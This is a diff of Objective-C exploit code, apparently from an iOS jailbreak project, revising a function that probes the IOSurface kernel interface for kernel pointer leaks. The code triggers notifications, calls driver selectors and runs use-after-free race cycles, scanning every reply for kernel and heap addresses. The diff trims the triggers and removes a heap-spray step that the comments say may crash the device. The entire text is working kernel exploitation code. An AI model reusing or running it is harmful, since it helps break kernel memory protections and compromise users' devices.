@@ -48504,9 +48504,6 @@ void iosurface_notify_trigger_leak(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnu
         typedef void*(*ioscrfn)(void*);
         typedef uint32_t(*iosgidfn)(void*);
         typedef void(*iossetvalfn)(void*, void*, void*);
-        typedef void(*iosremvalfn)(void*, void*);
-        typedef int(*ioslockfn)(void*, uint32_t);
-        typedef int(*iosunlockfn)(void*, uint32_t, uint32_t*);
         typedef int(*iosfn)(unsigned int, uint32_t, const uint64_t*, uint32_t, const void*, size_t, uint64_t*, uint32_t*, void*, size_t*);
         typedef int(*iosafn)(unsigned int, uint32_t, unsigned int, uint64_t*, uint32_t, const uint64_t*, uint32_t, const void*, size_t, void*, uint32_t*, uint64_t*, uint32_t*);
         typedef void(*cfrel_fn)(void*);
@@ -48523,9 +48520,6 @@ void iosurface_notify_trigger_leak(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnu
         ioscrfn sym_create = (ioscrfn)dlsym(iosfh, "IOSurfaceCreate");
         iosgidfn sym_getid = (iosgidfn)dlsym(iosfh, "IOSurfaceGetID");
         iossetvalfn sym_setval = (iossetvalfn)dlsym(iosfh, "IOSurfaceSetValue");
-        iosremvalfn sym_remval = (iosremvalfn)dlsym(iosfh, "IOSurfaceRemoveValue");
-        ioslockfn sym_lock = (ioslockfn)dlsym(iosfh, "IOSurfaceLock");
-        iosunlockfn sym_unlock = (iosunlockfn)dlsym(iosfh, "IOSurfaceUnlock");
         cfrel_fn sym_cfr = (cfrel_fn)dlsym(RTLD_DEFAULT, "CFRelease");
 
         iosfn sym_call = (iosfn)dlsym(RTLD_DEFAULT, "IOConnectCallMethod");
@@ -48573,8 +48567,9 @@ void iosurface_notify_trigger_leak(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnu
 
         if (isr_stopped()) { results[@"verdict"] = @"STOPPED"; sym_sc(conn); if (sym_cfr) sym_cfr(surfRef); done(results); return; }
 
-        // KK1: Register + trigger notification via surface modification + receive msg
-        log(@"JB73: --- KK1: Notification trigger via surface events ---");
+        // KK1: Register + trigger notification via SetValue only + receive msg
+        // NO Lock/Unlock/RemoveValue — they may crash on iOS 27
+        log(@"JB73: --- KK1: Notification trigger via SetValue only ---");
         int kk1_msgs = 0;
         int kk1_kptrs = 0;
         uint64_t kk1_leaked = 0;
@@ -48586,36 +48581,20 @@ void iosurface_notify_trigger_leak(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnu
             int r17 = jb41_callSel(conn, 17, regIn, 24, 1, wp, sym_call, sym_async);
             log([NSString stringWithFormat:@"JB73: KK1 register=0x%x", (unsigned)r17]);
 
-            // Try multiple triggers to provoke notification delivery
-            const char *triggerNames[] = {"SetValue", "RemoveValue", "Lock+Unlock", "SetValue2", "Lock+Unlock2"};
-            for (int t = 0; t < 5; t++) {
+            for (int t = 0; t < 3; t++) {
                 if (isr_stopped()) break;
-
-                if (t == 0 || t == 3) {
-                    NSString *key = [NSString stringWithFormat:@"ntrig_%d", t];
-                    NSData *val = [NSData dataWithBytes:"\xAA\xBB\xCC\xDD" length:4];
-                    if (sym_setval) sym_setval(surfRef, (__bridge void *)key, (__bridge void *)val);
-                } else if (t == 1) {
-                    if (sym_remval) sym_remval(surfRef, (__bridge void *)@"ntrig_0");
-                } else {
-                    if (sym_lock) sym_lock(surfRef, 0);
-                    usleep(1000);
-                    if (sym_unlock) {
-                        uint32_t seed = 0;
-                        sym_unlock(surfRef, 0, &seed);
-                    }
-                }
-
+                NSString *key = [NSString stringWithFormat:@"ntrig_%d", t];
+                NSData *val = [NSData dataWithBytes:"\xAA\xBB\xCC\xDD" length:4];
+                if (sym_setval) sym_setval(surfRef, (__bridge void *)key, (__bridge void *)val);
                 usleep(50000);
+
                 uint8_t msgBuf[512];
                 memset(msgBuf, 0, 512);
                 int mr = sym_mach_msg(msgBuf, 0x2 | 0x100, 0, 512, wp, 500, 0);
-
                 if (mr == 0) {
                     kk1_msgs++;
                     int msz = *(uint32_t *)(msgBuf + 4);
-                    log([NSString stringWithFormat:@"JB73: KK1 trigger=%s GOT MSG size=%d", triggerNames[t], msz]);
-
+                    log([NSString stringWithFormat:@"JB73: KK1 t=%d GOT MSG size=%d", t, msz]);
                     NSMutableString *hex = [NSMutableString stringWithString:@"JB73: KK1 raw: "];
                     int dl = msz < 128 ? msz : 128;
                     for (int i = 0; i < dl; i++) {
@@ -48623,59 +48602,38 @@ void iosurface_notify_trigger_leak(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnu
                         if ((i & 3) == 3) [hex appendString:@" "];
                     }
                     log(hex);
-
                     for (int off = 0; off + 8 <= msz && off + 8 <= 512; off += 4) {
                         uint64_t qw = 0;
                         memcpy(&qw, msgBuf + off, 8);
                         if ((qw & 0xFFFFFF0000000000ULL) == 0xFFFFFE0000000000ULL) {
                             kk1_kptrs++;
                             if (!kk1_leaked) kk1_leaked = qw;
-                            log([NSString stringWithFormat:@"JB73: !! KK1 KPTR trigger=%s off=%d val=0x%llx",
-                                 triggerNames[t], off, qw]);
+                            log([NSString stringWithFormat:@"JB73: !! KK1 KPTR t=%d off=%d val=0x%llx", t, off, qw]);
                         }
-                        if ((qw & 0xFFFFFFF000000000ULL) == 0xFFFFFFE000000000ULL) {
-                            kk1_kptrs++;
-                            if (!kk1_leaked) kk1_leaked = qw;
-                            log([NSString stringWithFormat:@"JB73: !! KK1 HEAP trigger=%s off=%d val=0x%llx",
-                                 triggerNames[t], off, qw]);
-                        }
-                    }
-
-                    // Drain additional messages
-                    for (int d = 0; d < 3; d++) {
-                        memset(msgBuf, 0, 512);
-                        if (sym_mach_msg(msgBuf, 0x2 | 0x100, 0, 512, wp, 100, 0) != 0) break;
-                        kk1_msgs++;
                     }
                 } else {
-                    log([NSString stringWithFormat:@"JB73: KK1 trigger=%s no msg (kr=0x%x)", triggerNames[t], (unsigned)mr]);
+                    log([NSString stringWithFormat:@"JB73: KK1 t=%d no msg (kr=0x%x)", t, (unsigned)mr]);
                 }
             }
 
             results[@"kk1_msgs"] = @(kk1_msgs);
             results[@"kk1_kptrs"] = @(kk1_kptrs);
             if (kk1_leaked) results[@"kk1_leaked"] = [NSString stringWithFormat:@"0x%llx", kk1_leaked];
-
             jb41_callSel(conn, 18, regIn, 24, 0, wp, sym_call, sym_async);
-            if (sym_remval) sym_remval(surfRef, (__bridge void *)@"ntrig_3");
             jb41_dropPort(wp);
         }
 
         if (isr_stopped()) { results[@"verdict"] = @"STOPPED"; sym_sc(conn); if (sym_cfr) sym_cfr(surfRef); done(results); return; }
 
-        // KK2: Selector output scan — SAFE selectors only (9-16, 19-25)
-        // sel0-8 are CRUD ops that crash with wrong inputs
-        log(@"JB73: --- KK2: Safe selector output scan (9-16,19-25) ---");
+        // KK2: Minimal selector probe — only sel9 (CopyAllValues) and sel10 (lookup)
+        log(@"JB73: --- KK2: Minimal selector probe (sel9, sel10) ---");
         int kk2_kptrs = 0;
         uint64_t kk2_leaked = 0;
         {
-            int selsToTry[] = {9, 10, 11, 12, 13, 14, 15, 16, 19, 20, 21, 22, 23, 24, 25};
-            int numSels = 15;
-
-            for (int si = 0; si < numSels; si++) {
+            int selsToTry[] = {9, 10};
+            for (int si = 0; si < 2; si++) {
                 if (isr_stopped()) break;
                 int sel = selsToTry[si];
-
                 uint64_t scalarIn[3] = {surfID, 0, 0};
                 uint64_t scalarOut[16];
                 memset(scalarOut, 0, sizeof(scalarOut));
@@ -48683,34 +48641,30 @@ void iosurface_notify_trigger_leak(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnu
                 uint8_t structOut[256];
                 memset(structOut, 0, 256);
                 size_t structOutSz = 256;
-
                 int kr = sym_call(conn, sel, scalarIn, 1, NULL, 0,
                                   scalarOut, &scalarOutCnt, structOut, &structOutSz);
-
-                int gotScalar = 0;
-                int gotStruct = 0;
+                log([NSString stringWithFormat:@"JB73: KK2 sel=%d kr=0x%x sCnt=%u stSz=%zu s0=0x%llx",
+                     sel, (unsigned)kr, scalarOutCnt, structOutSz, scalarOut[0]]);
                 if (kr == 0 || kr == (int)0xE00002C2) {
                     for (uint32_t j = 0; j < scalarOutCnt && j < 16; j++) {
-                        if (scalarOut[j] != 0) gotScalar = 1;
                         if ((scalarOut[j] & 0xFFFFFF0000000000ULL) == 0xFFFFFE0000000000ULL) {
                             kk2_kptrs++;
                             if (!kk2_leaked) kk2_leaked = scalarOut[j];
-                            log([NSString stringWithFormat:@"JB73: !! KK2 SCALAR_KPTR sel=%d idx=%u val=0x%llx",
-                                 sel, j, scalarOut[j]]);
-                        }
-                        if ((scalarOut[j] & 0xFFFFFFF000000000ULL) == 0xFFFFFFE000000000ULL) {
-                            kk2_kptrs++;
-                            if (!kk2_leaked) kk2_leaked = scalarOut[j];
-                            log([NSString stringWithFormat:@"JB73: !! KK2 SCALAR_HEAP sel=%d idx=%u val=0x%llx",
+                            log([NSString stringWithFormat:@"JB73: !! KK2 KPTR sel=%d idx=%u val=0x%llx",
                                  sel, j, scalarOut[j]]);
                         }
                     }
-
                     if (structOutSz > 0 && structOutSz <= 256) {
+                        NSMutableString *hex = [NSMutableString stringWithFormat:@"JB73: KK2 sel=%d struct: ", sel];
+                        int dl = (int)structOutSz < 64 ? (int)structOutSz : 64;
+                        for (int i = 0; i < dl; i++) {
+                            [hex appendFormat:@"%02x", structOut[i]];
+                            if ((i & 3) == 3) [hex appendString:@" "];
+                        }
+                        log(hex);
                         for (size_t off = 0; off + 8 <= structOutSz; off += 4) {
                             uint64_t qw = 0;
                             memcpy(&qw, structOut + off, 8);
-                            if (qw != 0) gotStruct = 1;
                             if ((qw & 0xFFFFFF0000000000ULL) == 0xFFFFFE0000000000ULL) {
                                 kk2_kptrs++;
                                 if (!kk2_leaked) kk2_leaked = qw;
@@ -48720,28 +48674,15 @@ void iosurface_notify_trigger_leak(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnu
                         }
                     }
                 }
-
-                log([NSString stringWithFormat:@"JB73: KK2 sel=%d kr=0x%x sCnt=%u stSz=%zu s0=0x%llx",
-                     sel, (unsigned)kr, scalarOutCnt, structOutSz, scalarOut[0]]);
-                if (gotStruct) {
-                    NSMutableString *hex = [NSMutableString stringWithFormat:@"JB73: KK2 sel=%d struct: ", sel];
-                    int dl = (int)structOutSz < 64 ? (int)structOutSz : 64;
-                    for (int i = 0; i < dl; i++) {
-                        [hex appendFormat:@"%02x", structOut[i]];
-                        if ((i & 3) == 3) [hex appendString:@" "];
-                    }
-                    log(hex);
-                }
             }
-
             results[@"kk2_kptrs"] = @(kk2_kptrs);
             if (kk2_leaked) results[@"kk2_leaked"] = [NSString stringWithFormat:@"0x%llx", kk2_leaked];
         }
 
         if (isr_stopped()) { results[@"verdict"] = @"STOPPED"; sym_sc(conn); if (sym_cfr) sym_cfr(surfRef); done(results); return; }
 
-        // KK3: Race condition — tight deregister/re-register loop
-        log(@"JB73: --- KK3: Race condition — tight UAF + immediate re-register ---");
+        // KK3: Race condition — 5 tight deregister/re-register cycles (no spray)
+        log(@"JB73: --- KK3: Race condition — 5 UAF cycles ---");
         int kk3_kptrs = 0;
         uint64_t kk3_leaked = 0;
         int kk3_stale_hits = 0;
@@ -48749,96 +48690,40 @@ void iosurface_notify_trigger_leak(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnu
             unsigned int wp = 0;
             mach_port_allocate(mach_task_self(), 1, &wp);
 
-            // Pre-exhaust zone with 128 properties (reduced from 512)
-            if (sym_setval && surfRef) {
-                for (int i = 0; i < 128; i++) {
-                    NSString *key = [NSString stringWithFormat:@"race_%03d", i];
-                    uint8_t val[32];
-                    memset(val, 0xAA, 32);
-                    NSData *data = [NSData dataWithBytes:val length:32];
-                    sym_setval(surfRef, (__bridge void *)key, (__bridge void *)data);
-                }
-            }
-
-            // 15 rapid UAF cycles
-            for (int cycle = 0; cycle < 15; cycle++) {
+            for (int cycle = 0; cycle < 5; cycle++) {
                 if (isr_stopped()) break;
-
                 uint64_t regIn[3] = {surfID, 0xCC73000000000000ULL | (uint64_t)cycle, 0};
-                jb41_callSel(conn, 17, regIn, 24, 1, wp, sym_call, sym_async);
-                // NO usleep — immediate deregister + re-register
-                jb41_callSel(conn, 18, regIn, 24, 0, wp, sym_call, sym_async);
-
-                // Immediately re-register — might land in just-freed slot before zeroing
+                int r1 = jb41_callSel(conn, 17, regIn, 24, 1, wp, sym_call, sym_async);
+                int r2 = jb41_callSel(conn, 18, regIn, 24, 0, wp, sym_call, sym_async);
                 uint64_t regIn2[3] = {surfID, 0xDD73000000000000ULL | (uint64_t)cycle, 0};
-                int rStale = jb41_callSel(conn, 17, regIn2, 24, 1, wp, sym_call, sym_async);
+                int r3 = jb41_callSel(conn, 17, regIn2, 24, 1, wp, sym_call, sym_async);
+                log([NSString stringWithFormat:@"JB73: KK3 c=%d reg=0x%x dereg=0x%x rereg=0x%x",
+                     cycle, (unsigned)r1, (unsigned)r2, (unsigned)r3]);
 
-                // After re-register, try to read output via sel with surfID
-                uint64_t scOut[4] = {0};
-                uint32_t scOutCnt = 4;
-                uint8_t stOut[64];
-                memset(stOut, 0, 64);
-                size_t stOutSz = 64;
-                uint64_t lookIn[3] = {surfID, 0, 0};
-                // sel10 = lookup by ID, might return internal data
-                sym_call(conn, 10, lookIn, 1, NULL, 0, scOut, &scOutCnt, stOut, &stOutSz);
-
-                for (uint32_t j = 0; j < scOutCnt && j < 4; j++) {
-                    if ((scOut[j] & 0xFFFFFF0000000000ULL) == 0xFFFFFE0000000000ULL) {
-                        kk3_kptrs++;
-                        kk3_stale_hits++;
-                        if (!kk3_leaked) kk3_leaked = scOut[j];
-                        log([NSString stringWithFormat:@"JB73: !! KK3 RACE_KPTR cycle=%d idx=%u val=0x%llx",
-                             cycle, j, scOut[j]]);
-                    }
-                }
-
-                // Cleanup
-                jb41_callSel(conn, 18, regIn2, 24, 0, wp, sym_call, sym_async);
-
-                // Also check mach msg on this cycle
                 uint8_t mb[512];
                 memset(mb, 0, 512);
-                int mr = sym_mach_msg(mb, 0x2 | 0x100, 0, 512, wp, 10, 0);
+                int mr = sym_mach_msg(mb, 0x2 | 0x100, 0, 512, wp, 50, 0);
                 if (mr == 0) {
-                    int msz = *(uint32_t *)(mb + 4);
-                    if (cycle < 5 || msz > 100) {
-                        log([NSString stringWithFormat:@"JB73: KK3 cycle=%d GOT MSG sz=%d", cycle, msz]);
-                        NSMutableString *hex = [NSMutableString stringWithString:@"JB73: KK3 raw: "];
-                        int dl = msz < 64 ? msz : 64;
-                        for (int i = 0; i < dl; i++) {
-                            [hex appendFormat:@"%02x", mb[i]];
-                            if ((i & 3) == 3) [hex appendString:@" "];
-                        }
-                        log(hex);
-                    }
                     kk3_stale_hits++;
+                    int msz = *(uint32_t *)(mb + 4);
+                    log([NSString stringWithFormat:@"JB73: KK3 c=%d GOT MSG sz=%d", cycle, msz]);
                     for (int off = 0; off + 8 <= msz && off + 8 <= 512; off += 4) {
                         uint64_t qw = 0;
                         memcpy(&qw, mb + off, 8);
                         if ((qw & 0xFFFFFF0000000000ULL) == 0xFFFFFE0000000000ULL) {
                             kk3_kptrs++;
                             if (!kk3_leaked) kk3_leaked = qw;
-                            log([NSString stringWithFormat:@"JB73: !! KK3 MSG_KPTR cycle=%d off=%d val=0x%llx",
-                                 cycle, off, qw]);
+                            log([NSString stringWithFormat:@"JB73: !! KK3 KPTR c=%d off=%d val=0x%llx", cycle, off, qw]);
                         }
                     }
                 }
-            }
-
-            // Cleanup
-            if (sym_remval && surfRef) {
-                for (int i = 0; i < 128; i++) {
-                    NSString *key = [NSString stringWithFormat:@"race_%03d", i];
-                    sym_remval(surfRef, (__bridge void *)key);
-                }
+                jb41_callSel(conn, 18, regIn2, 24, 0, wp, sym_call, sym_async);
             }
             jb41_dropPort(wp);
-
             results[@"kk3_kptrs"] = @(kk3_kptrs);
             results[@"kk3_stale_hits"] = @(kk3_stale_hits);
             if (kk3_leaked) results[@"kk3_leaked"] = [NSString stringWithFormat:@"0x%llx", kk3_leaked];
-            log([NSString stringWithFormat:@"JB73: KK3 stale_hits=%d kptrs=%d", kk3_stale_hits, kk3_kptrs]);
+            log([NSString stringWithFormat:@"JB73: KK3 hits=%d kptrs=%d", kk3_stale_hits, kk3_kptrs]);
         }
 
         if (isr_stopped()) { results[@"verdict"] = @"STOPPED"; sym_sc(conn); if (sym_cfr) sym_cfr(surfRef); done(results); return; }
@@ -48869,20 +48754,13 @@ void iosurface_notify_trigger_leak(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnu
                 jb41_callSel(conn2, 17, regIn2, 24, 1, wp2, sym_call, sym_async);
                 log(@"JB73: KK4 registered on both connections");
 
-                // Trigger notifications via surface modification
-                for (int t = 0; t < 3; t++) {
+                // Trigger via SetValue only (no Lock/Unlock/RemoveValue)
+                for (int t = 0; t < 2; t++) {
                     NSString *key = [NSString stringWithFormat:@"cross_%d", t];
                     NSData *val = [NSData dataWithBytes:"\xEE\xFF" length:2];
                     if (sym_setval) sym_setval(surfRef, (__bridge void *)key, (__bridge void *)val);
-                    if (sym_lock) sym_lock(surfRef, 0);
-                    usleep(1000);
-                    if (sym_unlock) {
-                        uint32_t seed = 0;
-                        sym_unlock(surfRef, 0, &seed);
-                    }
                     usleep(50000);
 
-                    // Check both ports
                     unsigned int ports[] = {wp1, wp2};
                     const char *pnames[] = {"wp1", "wp2"};
                     for (int p = 0; p < 2; p++) {
@@ -48893,32 +48771,25 @@ void iosurface_notify_trigger_leak(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnu
                             kk4_msgs++;
                             int msz = *(uint32_t *)(mb + 4);
                             log([NSString stringWithFormat:@"JB73: KK4 t=%d %s MSG sz=%d", t, pnames[p], msz]);
-
-                            NSMutableString *hex = [NSMutableString stringWithFormat:@"JB73: KK4 %s raw: ", pnames[p]];
+                            NSMutableString *hex = [NSMutableString stringWithFormat:@"JB73: KK4 raw: "];
                             int dl = msz < 128 ? msz : 128;
                             for (int i = 0; i < dl; i++) {
                                 [hex appendFormat:@"%02x", mb[i]];
                                 if ((i & 3) == 3) [hex appendString:@" "];
                             }
                             log(hex);
-
                             for (int off = 0; off + 8 <= msz && off + 8 <= 512; off += 4) {
                                 uint64_t qw = 0;
                                 memcpy(&qw, mb + off, 8);
                                 if ((qw & 0xFFFFFF0000000000ULL) == 0xFFFFFE0000000000ULL) {
                                     kk4_kptrs++;
                                     if (!kk4_leaked) kk4_leaked = qw;
-                                    log([NSString stringWithFormat:@"JB73: !! KK4 CROSS_KPTR %s off=%d val=0x%llx",
+                                    log([NSString stringWithFormat:@"JB73: !! KK4 KPTR %s off=%d val=0x%llx",
                                          pnames[p], off, qw]);
-                                }
-                                if ((qw & 0xFFFFFFF000000000ULL) == 0xFFFFFFE000000000ULL) {
-                                    kk4_kptrs++;
-                                    if (!kk4_leaked) kk4_leaked = qw;
                                 }
                             }
                         }
                     }
-                    if (sym_remval) sym_remval(surfRef, (__bridge void *)key);
                 }
 
                 jb41_callSel(conn, 18, regIn1, 24, 0, wp1, sym_call, sym_async);
